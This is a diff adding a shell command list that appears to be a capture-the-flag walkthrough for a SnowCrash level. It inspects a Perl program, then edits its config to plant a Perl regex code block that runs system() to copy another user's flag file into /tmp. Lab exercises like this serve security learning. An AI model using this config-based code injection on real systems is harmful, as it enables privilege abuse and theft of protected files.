@@ -1,0 +1,14 @@
+id
+find / -type f -group raven 2>/dev/null
+ls -l /opt/snowcrash/level06/raven*
+file /opt/snowcrash/level06/raven.pl
+less /opt/snowcrash/level06/raven.pl
+ls -l /etc/raven/raven.conf
+cat /etc/raven/raven.conf
+mkdir /tmp/raven_logs
+echo 'test' > /tmp/raven_logs/test0.log
+nano /etc/raven/raven.conf
+... log_dir          = /tmp/raven_logs
+... loglevel_pattern = (?{ system("cat /home/flag06/.flag > /tmp/flag06") })
+/opt/snowcrash/level06/raven
+cat /tmp/flag06
